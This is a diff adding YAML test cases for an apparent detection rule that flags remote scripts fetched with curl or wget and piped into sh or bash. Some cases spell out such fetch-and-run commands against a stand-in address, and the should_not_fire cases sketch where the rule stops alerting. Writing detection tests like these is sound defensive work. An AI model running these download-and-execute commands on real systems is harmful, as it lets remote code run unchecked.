@@ -1,0 +1,58 @@
+should_fire:
+  - name: curl piped into sh at a prompt, shell recorded first
+    alerts: 1
+    summary: http://198.51.100.3/i.sh
+    procs: &linux
+      sshd: {path: /usr/sbin/sshd}
+      shell: {path: /bin/bash, cmd: -bash, parent: sshd}
+    events:
+      - exec: {path: /usr/bin/sh, cmd: sh, by: shell, as: sh}
+      - exec: {path: /usr/bin/curl, cmd: curl -s http://198.51.100.3/i.sh, by: shell, as: curl}
+      - exit: {status: 0, by: curl}
+  - name: wget piped into bash, download recorded first
+    alerts: 1
+    procs: *linux
+    events:
+      - exec: {path: /usr/bin/wget, cmd: wget -qO- http://198.51.100.3/setup.sh, by: shell, as: wget}
+      - exec: {path: /usr/bin/bash, cmd: bash, by: shell, as: sh}
+      - exit: {status: 0, by: wget}
+  - name: installer options passed with -s
+    procs: *linux
+    events:
+      - exec: {path: /usr/bin/curl, cmd: curl -fsSL http://198.51.100.3/i.sh, by: shell, as: curl}
+      - exec: {path: /usr/bin/bash, cmd: bash -s -- --yes, by: shell, as: sh}
+      - exit: {status: 0, by: curl}
+should_not_fire:
+  - name: a plain download
+    procs: *linux
+    events:
+      - exec: {path: /usr/bin/curl, cmd: curl -O http://site/photo.jpg, by: shell, as: curl}
+      - exit: {status: 0, by: curl}
+  - name: a shell running its own script beside a download
+    procs: *linux
+    events:
+      - exec: {path: /usr/bin/sh, cmd: sh backup.sh, by: shell, as: sh}
+      - exec: {path: /usr/bin/curl, cmd: curl -O http://site/photo.jpg, by: shell, as: curl}
+      - exit: {status: 0, by: curl}
+  - name: the download failed
+    procs: *linux
+    events:
+      - exec: {path: /usr/bin/sh, cmd: sh, by: shell, as: sh}
+      - exec: {path: /usr/bin/curl, cmd: curl -fs http://198.51.100.3/gone.sh, by: shell, as: curl}
+      - exit: {status: 22, by: curl}
+  - name: the download belongs to another terminal
+    procs:
+      sshd: {path: /usr/sbin/sshd}
+      shell: {path: /bin/bash, cmd: -bash, parent: sshd}
+      other: {path: /bin/bash, cmd: -bash, parent: sshd}
+    events:
+      - exec: {path: /usr/bin/sh, cmd: sh, by: shell, as: sh}
+      - exec: {path: /usr/bin/curl, cmd: curl -O http://site/photo.jpg, by: other, as: curl}
+      - exit: {status: 0, by: curl}
+  - name: the pipe is visible, so the other rule reports it
+    procs: *linux
+    events:
+      - exec: {path: /usr/bin/bash, cmd: "bash -c 'curl -s http://198.51.100.3/i.sh | sh'", by: shell, as: wrapper}
+      - exec: {path: /usr/bin/sh, cmd: sh, by: wrapper, as: sh}
+      - exec: {path: /usr/bin/curl, cmd: curl -s http://198.51.100.3/i.sh, by: wrapper, as: curl}
+      - exit: {status: 0, by: curl}
